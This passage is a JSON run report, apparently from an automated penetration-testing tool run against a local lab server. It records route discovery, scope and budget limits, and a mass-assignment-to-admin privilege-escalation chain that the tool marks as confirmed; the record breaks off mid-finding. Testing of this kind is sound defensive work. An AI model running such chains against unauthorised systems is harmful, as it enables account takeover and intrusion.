@@ -1,0 +1,2671 @@
+{
+  "mode": "automated_live_pipeline",
+  "schema_version": 3,
+  "run_id": "145d9f627abe48469fe83c8ce0fe34c7",
+  "duration_seconds": 12.48,
+  "timestamp": "2026-12-23T04:29:49.449937+00:00",
+  "scanner_status": {
+    "nuclei": "disabled",
+    "ffuf": "disabled",
+    "katana": "completed",
+    "arjun": "disabled"
+  },
+  "rag_enabled": false,
+  "adaptive_enabled": false,
+  "reasoning_mode": "fallback",
+  "chain_hypothesis_generation": "deterministic_contracts",
+  "automated_chain_families": [
+    "mass_assignment_to_admin",
+    "multi_session_idor_read"
+  ],
+  "continuation_policy": "batch",
+  "finding_first_status": "disabled",
+  "spa_fallback_route_count": 0,
+  "route_discovery": {
+    "queued_route_count": 4,
+    "verified_spa_route_count": 0,
+    "unverified_spa_route_count": 0,
+    "scanner_coverage": {
+      "nuclei": {
+        "status": "disabled",
+        "process_status": "not_run",
+        "targets_submitted_count": 0,
+        "routes_submitted_count": 0,
+        "targets_skipped_due_to_budget_count": 0,
+        "skipped_due_to_budget_count": 0,
+        "targets_skipped_due_to_uncertainty_count": 0,
+        "targets_skipped_as_spa_fallback_count": 0,
+        "targets_rejected_not_found_count": 0,
+        "targets_skipped_as_static_resource_count": 0,
+        "requests_recorded": 0,
+        "per_route_scan_confirmation_available": false,
+        "routes_submitted": [],
+        "skipped_due_to_budget": [],
+        "skipped_due_to_uncertainty": [],
+        "targets_submitted": [],
+        "targets_skipped_due_to_budget": [],
+        "targets_skipped_due_to_uncertainty": [],
+        "targets_skipped_as_spa_fallback": [],
+        "targets_rejected_not_found": [],
+        "targets_skipped_as_static_resource": []
+      },
+      "arjun": {
+        "status": "disabled",
+        "process_status": "not_run",
+        "targets_submitted_count": 0,
+        "routes_submitted_count": 0,
+        "targets_skipped_due_to_budget_count": 0,
+        "skipped_due_to_budget_count": 0,
+        "targets_skipped_due_to_uncertainty_count": 0,
+        "targets_skipped_as_spa_fallback_count": 0,
+        "targets_rejected_not_found_count": 0,
+        "targets_skipped_as_static_resource_count": 0,
+        "requests_recorded": 0,
+        "per_route_scan_confirmation_available": false,
+        "routes_submitted": [],
+        "skipped_due_to_budget": [],
+        "skipped_due_to_uncertainty": [],
+        "targets_submitted": [],
+        "targets_skipped_due_to_budget": [],
+        "targets_skipped_due_to_uncertainty": [],
+        "targets_skipped_as_spa_fallback": [],
+        "targets_rejected_not_found": [],
+        "targets_skipped_as_static_resource": []
+      }
+    },
+    "route_queue": [
+      {
+        "url": "http://127.0.0.1:54647/",
+        "methods": [
+          "GET"
+        ],
+        "sources": [
+          "katana",
+          "supplied_target"
+        ],
+        "evidence": [
+          "operator_supplied_target",
+          "response_observed"
+        ],
+        "reference_kinds": [],
+        "media_types": [
+          "text/html"
+        ]
+      },
+      {
+        "url": "http://127.0.0.1:54647/identity/sessions",
+        "methods": [
+          "POST"
+        ],
+        "sources": [
+          "katana_html"
+        ],
+        "evidence": [
+          "route_reference"
+        ],
+        "reference_kinds": [
+          "form"
+        ],
+        "media_types": []
+      },
+      {
+        "url": "http://127.0.0.1:54647/members/enroll",
+        "methods": [
+          "POST"
+        ],
+        "sources": [
+          "katana_html"
+        ],
+        "evidence": [
+          "route_reference"
+        ],
+        "reference_kinds": [
+          "form"
+        ],
+        "media_types": []
+      },
+      {
+        "url": "http://127.0.0.1:54647/workspace/operations/overview",
+        "methods": [
+          "GET"
+        ],
+        "sources": [
+          "katana",
+          "katana_html"
+        ],
+        "evidence": [
+          "response_observed",
+          "route_reference"
+        ],
+        "reference_kinds": [
+          "link"
+        ],
+        "media_types": [
+          "application/json"
+        ]
+      }
+    ],
+    "spa_fallback_verification": []
+  },
+  "validation_control": {
+    "mode": "automated_scope_preflight",
+    "events": [
+      {
+        "kind": "hypothesis",
+        "hypothesis_id": "H-001",
+        "hypothesis_index": 1,
+        "chain_type": "mass_assignment_to_admin",
+        "action": "auto_approve",
+        "reason_code": "in_scope_bounded_plan",
+        "timestamp": "2026-12-23T04:29:48.821581+00:00"
+      },
+      {
+        "kind": "validation_step",
+        "hypothesis_id": "H-001",
+        "chain_type": "mass_assignment_to_admin",
+        "step_index": 1,
+        "action": "auto_approve",
+        "reason_code": "in_scope_bounded_step",
+        "method": "POST",
+        "timestamp": "2026-12-23T04:29:48.821808+00:00"
+      },
+      {
+        "kind": "validation_step",
+        "hypothesis_id": "H-001",
+        "chain_type": "mass_assignment_to_admin",
+        "step_index": 2,
+        "action": "auto_approve",
+        "reason_code": "in_scope_bounded_step",
+        "method": "POST",
+        "timestamp": "2026-12-23T04:29:48.824882+00:00"
+      },
+      {
+        "kind": "validation_step",
+        "hypothesis_id": "H-001",
+        "chain_type": "mass_assignment_to_admin",
+        "step_index": 3,
+        "action": "auto_approve",
+        "reason_code": "in_scope_bounded_step",
+        "method": "GET",
+        "timestamp": "2026-12-23T04:29:49.031620+00:00"
+      }
+    ]
+  },
+  "authenticated": false,
+  "profile": "fixtures/phase12/membership-access-mass-assignment-profile.yaml",
+  "profile_adapter": "phase12-nested-workspace-membership",
+  "profile_fields_used": [
+    "admin_confirmation",
+    "auth_header",
+    "auth_prefix",
+    "login_content_type",
+    "login_fields",
+    "login_identity_field",
+    "login_method",
+    "login_password_field",
+    "login_path",
+    "privilege_fields",
+    "privilege_values",
+    "protected_method",
+    "protected_path",
+    "register_content_type",
+    "register_method",
+    "register_path",
+    "registration_assertion",
+    "registration_domain",
+    "registration_fields",
+    "registration_identity_field",
+    "registration_password_field",
+    "token_paths"
+  ],
+  "observed_evidence": {
+    "finding_count": 5,
+    "sources": [
+      "katana",
+      "katana_html"
+    ]
+  },
+  "findings_count": 5,
+  "metrics": {
+    "evidence_quality": {
+      "grades": {
+        "E0": 0,
+        "E1": 0,
+        "E2": 1
+      },
+      "not_assessable": 0,
+      "confirmations_needing_review": 0
+    },
+    "total_hypotheses": 1,
+    "confirmed_hypotheses": 1,
+    "unique_confirmed_families": 1,
+    "outcomes": {
+      "confirmed": 1
+    },
+    "confirmation_rate": 1.0,
+    "benchmark": null,
+    "scanner_completion": "complete",
+    "validation_health": {
+      "recorded_responses": 4,
+      "http_429": 0,
+      "http_5xx": 0,
+      "http_503": 0,
+      "transport_errors": 0
+    },
+    "baseline_findings_count": null,
+    "baseline_status": "disabled",
+    "partial_chains": 0,
+    "finding_class_counts": {
+      "exposure": 0,
+      "authn": 1,
+      "authz": 0,
+      "session": 0,
+      "injection": 0,
+      "data_flow": 0,
+      "client_policy": 0,
+      "availability": 0,
+      "configuration": 4
+    },
+    "coverage_gaps": [
+      "exposure",
+      "session",
+      "injection",
+      "data_flow",
+      "client_policy",
+      "availability"
+    ],
+    "scope": {
+      "allowed_origin_count": 1,
+      "denied_path_count": 0,
+      "allowed_scanners": "all selected",
+      "scanner_requests_per_second": {
+        "arjun": 5,
+        "ffuf": 5,
+        "katana": 5,
+        "nuclei": 20
+      },
+      "total_http_requests": 7,
+      "total_http_request_budget": 300,
+      "validation_request_reserve": 11,
+      "budget_exhausted": false,
+      "scanner_budget_exhausted": false,
+      "requests_per_second": 5.0,
+      "max_run_seconds": 1800,
+      "max_response_bytes": 8388608,
+      "max_total_response_bytes": 67108864,
+      "total_response_bytes": 1161,
+      "request_counts_by_component": {
+        "preflight": 1,
+        "scanner:katana": 2,
+        "validator": 3,
+        "validator_unauthenticated_baseline": 1
+      },
+      "python_http_requests": 5,
+      "python_http_request_budget": 300,
+      "python_requests_per_second": 5.0,
+      "audit_log_enabled": false,
+      "kill_switch_enabled": true,
+      "kill_switch_active": false,
+      "scanner_runs": [
+        {
+          "scanner": "katana",
+          "outcome": "completed",
+          "return_code": 0,
+          "elapsed_seconds": 11.722
+        }
+      ],
+      "scanner_request_counts": {
+        "arjun": 0,
+        "ffuf": 0,
+        "katana": 2,
+        "nuclei": 0
+      }
+    },
+    "lab_oracle_enabled": false,
+    "planner": {
+      "graph_chain_count": 0,
+      "pddl_chain_count": 0,
+      "overlap": [],
+      "graph_only": [],
+      "pddl_only": [],
+      "graph_edge_count": 1,
+      "comparison_scope": "host_and_class_pattern",
+      "states_explored": 1
+    },
+    "validation_mode": "automated",
+    "validation_control_counts": {
+      "hypotheses_approved": 1,
+      "hypotheses_held": 0,
+      "steps_approved": 3,
+      "steps_blocked": 0
+    },
+    "rag_enabled": false,
+    "llm_enabled": false,
+    "reasoning_mode": "fallback",
+    "chain_hypothesis_generation": "deterministic_contracts",
+    "automated_chain_families": [
+      "mass_assignment_to_admin",
+      "multi_session_idor_read"
+    ],
+    "chain_contract_diagnostics": [
+      {
+        "family": "mass_assignment_to_admin",
+        "state": "ready",
+        "reason": "All required operations and final-effect checks are bound.",
+        "missing": []
+      },
+      {
+        "family": "multi_session_idor_read",
+        "state": "abstained",
+        "reason": "Required evidence or profile details are missing.",
+        "missing": [
+          "profile.idor_workflow"
+        ]
+      }
+    ],
+    "continuation_policy": "batch",
+    "validation_configuration": {
+      "requested": {
+        "adaptive": false,
+        "repair_with_llm": false,
+        "continuation_with_llm": false,
+        "continuation_policy": "llm"
+      },
+      "effective": {
+        "adaptive": false,
+        "repair_with_llm": false,
+        "continuation_with_llm": false,
+        "continuation_policy": "batch"
+      },
+      "overrides": [
+        {
+          "setting": "continuation_policy",
+          "requested": "llm",
+          "effective": "batch",
+          "reason": "Continuation policy is not applied when adaptive validation is disabled."
+        }
+      ]
+    },
+    "finding_first_status": "disabled",
+    "spa_fallback_route_count": 0,
+    "llm_controls": {
+      "chain_hypothesis_generation": false,
+      "candidate_recipe_execution": false,
+      "finding_first_advisory": false,
+      "validation_repair": false,
+      "validation_continuation": false,
+      "requested_validation_repair": false,
+      "requested_validation_continuation": false
+    },
+    "continuation_warning": null,
+    "finding_first_proposals": 0,
+    "belief_truth_counts": {
+      "true": 13,
+      "false": 0,
+      "unknown": 11
+    }
+  },
+  "scope": {
+    "allowed_origin_count": 1,
+    "denied_path_count": 0,
+    "allowed_scanners": "all selected",
+    "scanner_requests_per_second": {
+      "arjun": 5,
+      "ffuf": 5,
+      "katana": 5,
+      "nuclei": 20
+    },
+    "total_http_requests": 7,
+    "total_http_request_budget": 300,
+    "validation_request_reserve": 11,
+    "budget_exhausted": false,
+    "scanner_budget_exhausted": false,
+    "requests_per_second": 5.0,
+    "max_run_seconds": 1800,
+    "max_response_bytes": 8388608,
+    "max_total_response_bytes": 67108864,
+    "total_response_bytes": 1161,
+    "request_counts_by_component": {
+      "preflight": 1,
+      "scanner:katana": 2,
+      "validator": 3,
+      "validator_unauthenticated_baseline": 1
+    },
+    "python_http_requests": 5,
+    "python_http_request_budget": 300,
+    "python_requests_per_second": 5.0,
+    "audit_log_enabled": false,
+    "kill_switch_enabled": true,
+    "kill_switch_active": false,
+    "scanner_runs": [
+      {
+        "scanner": "katana",
+        "outcome": "completed",
+        "return_code": 0,
+        "elapsed_seconds": 11.722
+      }
+    ],
+    "scanner_request_counts": {
+      "arjun": 0,
+      "ffuf": 0,
+      "katana": 2,
+      "nuclei": 0
+    }
+  },
+  "planner": {
+    "schema_version": 1,
+    "status": "candidate_only",
+    "objective": "security-impact",
+    "semantics": "hand_defined_taxonomy_v2",
+    "initial_predicates": [
+      {
+        "predicate": "authn_surface",
+        "host": "127.0.0.1:54647"
+      },
+      {
+        "predicate": "configuration_observed",
+        "host": "127.0.0.1:54647"
+      }
+    ],
+    "plans": [],
+    "comparison": {
+      "graph_chain_count": 0,
+      "pddl_chain_count": 0,
+      "overlap": [],
+      "graph_only": [],
+      "pddl_only": [],
+      "graph_edge_count": 1,
+      "comparison_scope": "host_and_class_pattern",
+      "states_explored": 1
+    },
+    "invariants": {
+      "planner_output_candidate_only": true,
+      "planner_actions_execute_http": false,
+      "closed_action_allowlist": true,
+      "predicates_from_findings_only": true
+    }
+  },
+  "belief_state": {
+    "schema_version": 1,
+    "truth_counts": {
+      "true": 13,
+      "false": 0,
+      "unknown": 11
+    },
+    "facts": [
+      {
+        "id": "F-001:finding_observed",
+        "subject": "F-001",
+        "predicate": "finding_observed",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "katana",
+            "record_id": "F-001",
+            "field": "finding_id"
+          }
+        ],
+        "explanation": "The normalizer recorded this finding; exploitability remains unestablished."
+      },
+      {
+        "id": "F-002:finding_observed",
+        "subject": "F-002",
+        "predicate": "finding_observed",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "katana_html",
+            "record_id": "F-002",
+            "field": "finding_id"
+          }
+        ],
+        "explanation": "The normalizer recorded this finding; exploitability remains unestablished."
+      },
+      {
+        "id": "F-003:finding_observed",
+        "subject": "F-003",
+        "predicate": "finding_observed",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "katana_html",
+            "record_id": "F-003",
+            "field": "finding_id"
+          }
+        ],
+        "explanation": "The normalizer recorded this finding; exploitability remains unestablished."
+      },
+      {
+        "id": "F-004:finding_observed",
+        "subject": "F-004",
+        "predicate": "finding_observed",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "katana_html",
+            "record_id": "F-004",
+            "field": "finding_id"
+          }
+        ],
+        "explanation": "The normalizer recorded this finding; exploitability remains unestablished."
+      },
+      {
+        "id": "F-005:finding_observed",
+        "subject": "F-005",
+        "predicate": "finding_observed",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "katana",
+            "record_id": "F-005",
+            "field": "finding_id"
+          }
+        ],
+        "explanation": "The normalizer recorded this finding; exploitability remains unestablished."
+      },
+      {
+        "id": "H-1:final_effect_assertion",
+        "subject": "H-1",
+        "predicate": "final_effect_assertion",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "validator_evidence",
+            "record_id": "H-1:E4",
+            "field": "E4.confirmation_ok"
+          }
+        ],
+        "explanation": "Whether the latest recorded final-effect assertion passed."
+      },
+      {
+        "id": "H-1:http_response_observed",
+        "subject": "H-1",
+        "predicate": "http_response_observed",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "validator_evidence",
+            "record_id": "H-1:E4",
+            "field": "status_code"
+          }
+        ],
+        "explanation": "At least one HTTP response was recorded for this hypothesis."
+      },
+      {
+        "id": "H-1:independent_corroboration",
+        "subject": "H-1",
+        "predicate": "independent_corroboration",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "validator_evidence",
+            "record_id": "H-1",
+            "field": "independent_observation"
+          }
+        ],
+        "explanation": "A distinct successful independent observation is recorded."
+      },
+      {
+        "id": "H-1:pipeline_status_confirmed",
+        "subject": "H-1",
+        "predicate": "pipeline_status_confirmed",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "pipeline_state",
+            "record_id": "H-1",
+            "field": "status"
+          }
+        ],
+        "explanation": "This records the pipeline label only; it is not an independent vulnerability claim."
+      },
+      {
+        "id": "H-1:seeded_lab_effect",
+        "subject": "H-1",
+        "predicate": "seeded_lab_effect",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "no_verified_lab_oracle_attestation",
+            "record_id": "H-1"
+          }
+        ],
+        "explanation": "No verified seeded-canary oracle result is recorded for this hypothesis."
+      },
+      {
+        "id": "H-1:strong_final_effect_assertion",
+        "subject": "H-1",
+        "predicate": "strong_final_effect_assertion",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "validator_evidence",
+            "record_id": "H-1:E4",
+            "field": "confirmation_assertions"
+          }
+        ],
+        "explanation": "A strong final-effect assertion was recorded as passing."
+      },
+      {
+        "id": "class:authn:observation_recorded",
+        "subject": "class:authn",
+        "predicate": "observation_recorded",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "katana",
+            "record_id": "F-005",
+            "field": "primary_class"
+          }
+        ],
+        "explanation": "At least one scanner observation was classified in this finding class."
+      },
+      {
+        "id": "class:authz:observation_recorded",
+        "subject": "class:authz",
+        "predicate": "observation_recorded",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "absence_is_not_negative_evidence",
+            "record_id": "authz"
+          }
+        ],
+        "explanation": "No finding was recorded; this does not establish that the class is absent."
+      },
+      {
+        "id": "class:availability:observation_recorded",
+        "subject": "class:availability",
+        "predicate": "observation_recorded",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "absence_is_not_negative_evidence",
+            "record_id": "availability"
+          }
+        ],
+        "explanation": "No finding was recorded; this does not establish that the class is absent."
+      },
+      {
+        "id": "class:client_policy:observation_recorded",
+        "subject": "class:client_policy",
+        "predicate": "observation_recorded",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "absence_is_not_negative_evidence",
+            "record_id": "client_policy"
+          }
+        ],
+        "explanation": "No finding was recorded; this does not establish that the class is absent."
+      },
+      {
+        "id": "class:configuration:observation_recorded",
+        "subject": "class:configuration",
+        "predicate": "observation_recorded",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "katana_html",
+            "record_id": "F-004",
+            "field": "primary_class"
+          }
+        ],
+        "explanation": "At least one scanner observation was classified in this finding class."
+      },
+      {
+        "id": "class:data_flow:observation_recorded",
+        "subject": "class:data_flow",
+        "predicate": "observation_recorded",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "absence_is_not_negative_evidence",
+            "record_id": "data_flow"
+          }
+        ],
+        "explanation": "No finding was recorded; this does not establish that the class is absent."
+      },
+      {
+        "id": "class:exposure:observation_recorded",
+        "subject": "class:exposure",
+        "predicate": "observation_recorded",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "absence_is_not_negative_evidence",
+            "record_id": "exposure"
+          }
+        ],
+        "explanation": "No finding was recorded; this does not establish that the class is absent."
+      },
+      {
+        "id": "class:injection:observation_recorded",
+        "subject": "class:injection",
+        "predicate": "observation_recorded",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "absence_is_not_negative_evidence",
+            "record_id": "injection"
+          }
+        ],
+        "explanation": "No finding was recorded; this does not establish that the class is absent."
+      },
+      {
+        "id": "class:session:observation_recorded",
+        "subject": "class:session",
+        "predicate": "observation_recorded",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "absence_is_not_negative_evidence",
+            "record_id": "session"
+          }
+        ],
+        "explanation": "No finding was recorded; this does not establish that the class is absent."
+      },
+      {
+        "id": "scanner:arjun:completed",
+        "subject": "scanner:arjun",
+        "predicate": "completed",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "scanner_status",
+            "record_id": "arjun",
+            "field": "status"
+          }
+        ],
+        "explanation": "Recorded scanner status: disabled."
+      },
+      {
+        "id": "scanner:ffuf:completed",
+        "subject": "scanner:ffuf",
+        "predicate": "completed",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "scanner_status",
+            "record_id": "ffuf",
+            "field": "status"
+          }
+        ],
+        "explanation": "Recorded scanner status: disabled."
+      },
+      {
+        "id": "scanner:katana:completed",
+        "subject": "scanner:katana",
+        "predicate": "completed",
+        "truth": "true",
+        "provenance": [
+          {
+            "source": "scanner_status",
+            "record_id": "katana",
+            "field": "status"
+          }
+        ],
+        "explanation": "Recorded scanner status: completed."
+      },
+      {
+        "id": "scanner:nuclei:completed",
+        "subject": "scanner:nuclei",
+        "predicate": "completed",
+        "truth": "unknown",
+        "provenance": [
+          {
+            "source": "scanner_status",
+            "record_id": "nuclei",
+            "field": "status"
+          }
+        ],
+        "explanation": "Recorded scanner status: disabled."
+      }
+    ],
+    "hypotheses": {
+      "H-1": {
+        "chain_type": "mass_assignment_to_admin",
+        "truth_values": {
+          "final_effect_assertion": "true",
+          "http_response_observed": "true",
+          "independent_corroboration": "true",
+          "pipeline_status_confirmed": "true",
+          "seeded_lab_effect": "unknown",
+          "strong_final_effect_assertion": "true"
+        },
+        "facts": [
+          {
+            "id": "H-1:final_effect_assertion",
+            "subject": "H-1",
+            "predicate": "final_effect_assertion",
+            "truth": "true",
+            "provenance": [
+              {
+                "source": "validator_evidence",
+                "record_id": "H-1:E4",
+                "field": "E4.confirmation_ok"
+              }
+            ],
+            "explanation": "Whether the latest recorded final-effect assertion passed."
+          },
+          {
+            "id": "H-1:http_response_observed",
+            "subject": "H-1",
+            "predicate": "http_response_observed",
+            "truth": "true",
+            "provenance": [
+              {
+                "source": "validator_evidence",
+                "record_id": "H-1:E4",
+                "field": "status_code"
+              }
+            ],
+            "explanation": "At least one HTTP response was recorded for this hypothesis."
+          },
+          {
+            "id": "H-1:independent_corroboration",
+            "subject": "H-1",
+            "predicate": "independent_corroboration",
+            "truth": "true",
+            "provenance": [
+              {
+                "source": "validator_evidence",
+                "record_id": "H-1",
+                "field": "independent_observation"
+              }
+            ],
+            "explanation": "A distinct successful independent observation is recorded."
+          },
+          {
+            "id": "H-1:pipeline_status_confirmed",
+            "subject": "H-1",
+            "predicate": "pipeline_status_confirmed",
+            "truth": "true",
+            "provenance": [
+              {
+                "source": "pipeline_state",
+                "record_id": "H-1",
+                "field": "status"
+              }
+            ],
+            "explanation": "This records the pipeline label only; it is not an independent vulnerability claim."
+          },
+          {
+            "id": "H-1:seeded_lab_effect",
+            "subject": "H-1",
+            "predicate": "seeded_lab_effect",
+            "truth": "unknown",
+            "provenance": [
+              {
+                "source": "no_verified_lab_oracle_attestation",
+                "record_id": "H-1"
+              }
+            ],
+            "explanation": "No verified seeded-canary oracle result is recorded for this hypothesis."
+          },
+          {
+            "id": "H-1:strong_final_effect_assertion",
+            "subject": "H-1",
+            "predicate": "strong_final_effect_assertion",
+            "truth": "true",
+            "provenance": [
+              {
+                "source": "validator_evidence",
+                "record_id": "H-1:E4",
+                "field": "confirmation_assertions"
+              }
+            ],
+            "explanation": "A strong final-effect assertion was recorded as passing."
+          }
+        ],
+        "unresolved": [
+          "seeded_lab_effect"
+        ]
+      }
+    },
+    "model_limits": [
+      "Unknown means unobserved or unsupported, not false.",
+      "Pipeline status and vulnerability truth are separate facts.",
+      "A lab-oracle fact is limited to a signed, manifest-seeded canary check.",
+      "No callback oracle or negative-control result is inferred."
+    ]
+  },
+  "target": "http://127.0.0.1:54647",
+  "artifact_directory": "/Users/vaishnavikomanduri/Desktop/web-chain-tool/data/raw/run-145d9f627abe48469fe83c8ce0fe34c7-xj3khnjg",
+  "scanners_used": [
+    "katana"
+  ],
+  "authentication_context": {
+    "cookies": [],
+    "headers": []
+  },
+  "findings": [
+    {
+      "type": "endpoint",
+      "value": "http://127.0.0.1:54647",
+      "source": "katana",
+      "response_context": {
+        "status": 200,
+        "media_type": "text/html",
+        "header_names": [
+          "content-length",
+          "content-type",
+          "date",
+          "server"
+        ],
+        "products": [
+          {
+            "product": "WebChainMeter",
+            "version": "1",
+            "source": "http_response_header",
+            "header": "server"
+          }
+        ]
+      },
+      "severity": "info",
+      "detail": {
+        "method": "GET",
+        "discovered_from_source": true,
+        "surface_markers": []
+      },
+      "finding_id": "F-001",
+      "id": "F-001",
+      "primary_class": "configuration",
+      "what_this_establishes": "A site structure, response header, form, or other configuration observation was recorded.",
+      "what_this_does_not_establish": "It does not establish exploitability or a security-impacting misconfiguration.",
+      "chain_roles": [
+        "candidate_surface"
+      ],
+      "candidate_families": [
+        "file_upload_to_rce",
+        "cors_misconfig_to_data_theft"
+      ],
+      "candidate_exploits": [
+        {
+          "family": "file_upload_to_rce",
+          "tested": false,
+          "outcome": "not_attempted"
+        },
+        {
+          "family": "cors_misconfig_to_data_theft",
+          "tested": false,
+          "outcome": "not_attempted"
+        }
+      ],
+      "suggested_manual_tests": [
+        "Verify the observation on a repeat request and inspect the relevant response headers.",
+        "Compare the setting with the application's intended security policy."
+      ],
+      "validation_steps": [
+        {
+          "title": "Replay the recorded observation",
+          "method": "GET",
+          "path": "/",
+          "headers": {},
+          "expected": "The same GET route and response shape should be observable; this confirms reachability only."
+        },
+        {
+          "title": "Inspect the relevant response headers",
+          "method": "GET",
+          "path": "/",
+          "headers": {},
+          "expected": "Confirm the same header, form, or route observation on a fresh response; configuration evidence is not exploit proof."
+        }
+      ],
+      "evidence_grade": "NA",
+      "verification_state": "not_applicable_discovery",
+      "evidence_review_requirements": [],
+      "assertion_strengths": []
+    },
+    {
+      "type": "discovered_endpoint",
+      "value": "http://127.0.0.1:54647/members/enroll",
+      "source": "katana_html",
+      "discovery_context": {
+        "source_status": 200,
+        "source_media_type": "text/html",
+        "source_header_names": [
+          "content-length",
+          "content-type",
+          "date",
+          "server"
+        ]
+      },
+      "severity": "info",
+      "detail": {
+        "discovered_from": "http://127.0.0.1:54647",
+        "reference_kind": "form",
+        "method": "POST",
+        "input_names": [
+          "handle",
+          "passphrase",
+          "membership.access"
+        ],
+        "enctype": "",
+        "file_input_names": [],
+        "content_type": "",
+        "body_shape": "",
+        "body_fields": [],
+        "surface_markers": []
+      },
+      "finding_id": "F-002",
+      "id": "F-002",
+      "primary_class": "configuration",
+      "what_this_establishes": "A site structure, response header, form, or other configuration observation was recorded.",
+      "what_this_does_not_establish": "It does not establish exploitability or a security-impacting misconfiguration.",
+      "chain_roles": [
+        "candidate_surface"
+      ],
+      "candidate_families": [
+        "file_upload_to_rce",
+        "cors_misconfig_to_data_theft"
+      ],
+      "candidate_exploits": [
+        {
+          "family": "file_upload_to_rce",
+          "tested": false,
+          "outcome": "not_attempted"
+        },
+        {
+          "family": "cors_misconfig_to_data_theft",
+          "tested": false,
+          "outcome": "not_attempted"
+        }
+      ],
+      "suggested_manual_tests": [
+        "Verify the observation on a repeat request and inspect the relevant response headers.",
+        "Compare the setting with the application's intended security policy."
+      ],
+      "validation_steps": [
+        {
+          "title": "Manual state-changing replay with authorized test data",
+          "method": "POST",
+          "path": "/members/enroll",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": {
+            "handle": "<TEST_HANDLE>",
+            "passphrase": "<AUTHORIZED_TEST_VALUE>",
+            "membership.access": "<TEST_MEMBERSHIP.ACCESS>"
+          },
+          "expected": "The same POST route and response shape should be observable; this confirms reachability only."
+        },
+        {
+          "title": "Inspect the relevant response headers",
+          "method": "GET",
+          "path": "/members/enroll",
+          "headers": {},
+          "expected": "Confirm the same header, form, or route observation on a fresh response; configuration evidence is not exploit proof."
+        }
+      ],
+      "evidence_grade": "NA",
+      "verification_state": "not_applicable_discovery",
+      "evidence_review_requirements": [],
+      "assertion_strengths": []
+    },
+    {
+      "type": "discovered_endpoint",
+      "value": "http://127.0.0.1:54647/identity/sessions",
+      "source": "katana_html",
+      "discovery_context": {
+        "source_status": 200,
+        "source_media_type": "text/html",
+        "source_header_names": [
+          "content-length",
+          "content-type",
+          "date",
+          "server"
+        ]
+      },
+      "severity": "info",
+      "detail": {
+        "discovered_from": "http://127.0.0.1:54647",
+        "reference_kind": "form",
+        "method": "POST",
+        "input_names": [
+          "handle",
+          "passphrase"
+        ],
+        "enctype": "",
+        "file_input_names": [],
+        "content_type": "",
+        "body_shape": "",
+        "body_fields": [],
+        "surface_markers": []
+      },
+      "finding_id": "F-003",
+      "id": "F-003",
+      "primary_class": "configuration",
+      "what_this_establishes": "A site structure, response header, form, or other configuration observation was recorded.",
+      "what_this_does_not_establish": "It does not establish exploitability or a security-impacting misconfiguration.",
+      "chain_roles": [
+        "candidate_surface"
+      ],
+      "candidate_families": [
+        "file_upload_to_rce",
+        "cors_misconfig_to_data_theft"
+      ],
+      "candidate_exploits": [
+        {
+          "family": "file_upload_to_rce",
+          "tested": false,
+          "outcome": "not_attempted"
+        },
+        {
+          "family": "cors_misconfig_to_data_theft",
+          "tested": false,
+          "outcome": "not_attempted"
+        }
+      ],
+      "suggested_manual_tests": [
+        "Verify the observation on a repeat request and inspect the relevant response headers.",
+        "Compare the setting with the application's intended security policy."
+      ],
+      "validation_steps": [
+        {
+          "title": "Manual state-changing replay with authorized test data",
+          "method": "POST",
+          "path": "/identity/sessions",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": {
+            "handle": "<TEST_HANDLE>",
+            "passphrase": "<AUTHORIZED_TEST_VALUE>"
+          },
+          "expected": "The same POST route and response shape should be observable; this confirms reachability only."
+        },
+        {
+          "title": "Inspect the relevant response headers",
+          "method": "GET",
+          "path": "/identity/sessions",
+          "headers": {},
+          "expected": "Confirm the same header, form, or route observation on a fresh response; configuration evidence is not exploit proof."
+        }
+      ],
+      "evidence_grade": "NA",
+      "verification_state": "not_applicable_discovery",
+      "evidence_review_requirements": [],
+      "assertion_strengths": []
+    },
+    {
+      "type": "discovered_endpoint",
+      "value": "http://127.0.0.1:54647/workspace/operations/overview",
+      "source": "katana_html",
+      "discovery_context": {
+        "source_status": 200,
+        "source_media_type": "text/html",
+        "source_header_names": [
+          "content-length",
+          "content-type",
+          "date",
+          "server"
+        ]
+      },
+      "severity": "info",
+      "detail": {
+        "discovered_from": "http://127.0.0.1:54647",
+        "reference_kind": "link",
+        "method": "GET",
+        "input_names": [],
+        "enctype": "",
+        "file_input_names": [],
+        "content_type": "",
+        "body_shape": "",
+        "body_fields": [],
+        "surface_markers": []
+      },
+      "finding_id": "F-004",
+      "id": "F-004",
+      "primary_class": "configuration",
+      "what_this_establishes": "A site structure, response header, form, or other configuration observation was recorded.",
+      "what_this_does_not_establish": "It does not establish exploitability or a security-impacting misconfiguration.",
+      "chain_roles": [
+        "candidate_surface"
+      ],
+      "candidate_families": [
+        "file_upload_to_rce",
+        "cors_misconfig_to_data_theft"
+      ],
+      "candidate_exploits": [
+        {
+          "family": "file_upload_to_rce",
+          "tested": false,
+          "outcome": "not_attempted"
+        },
+        {
+          "family": "cors_misconfig_to_data_theft",
+          "tested": false,
+          "outcome": "not_attempted"
+        }
+      ],
+      "suggested_manual_tests": [
+        "Verify the observation on a repeat request and inspect the relevant response headers.",
+        "Compare the setting with the application's intended security policy."
+      ],
+      "validation_steps": [
+        {
+          "title": "Replay the recorded observation",
+          "method": "GET",
+          "path": "/workspace/operations/overview",
+          "headers": {},
+          "expected": "The same GET route and response shape should be observable; this confirms reachability only."
+        },
+        {
